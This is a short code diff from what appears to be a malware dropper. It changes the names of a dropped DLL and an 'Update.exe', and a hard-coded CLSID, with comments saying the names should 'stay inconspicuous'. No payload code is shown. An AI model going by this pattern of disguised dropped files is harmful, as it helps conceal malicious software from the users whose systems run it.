@@ -5,11 +5,11 @@
 #include "resource.h"
 
 // Names for the dropped files (can be anything, but stay inconspicuous)
-const char* TARGET_DLL_NAME = "ClipboardServer.dll";
+const char* TARGET_DLL_NAME = "hello.dll";
 const char* TARGET_EXE_NAME = "Update.exe";   // choose something fitting
 
 // Hard‑coded CLSID – change to your own GUID
-const char* CLSID_GUID = "{B3FE7F3F-B175-4159-A2DC-0F7F6606A878}";
+const char* CLSID_GUID = "{6d88dda9-359a-46d7-93d5-f1ea8995ab61}";
 
 // ------------------------------------------------------------
 // 1. Drop a single resource to a given file path
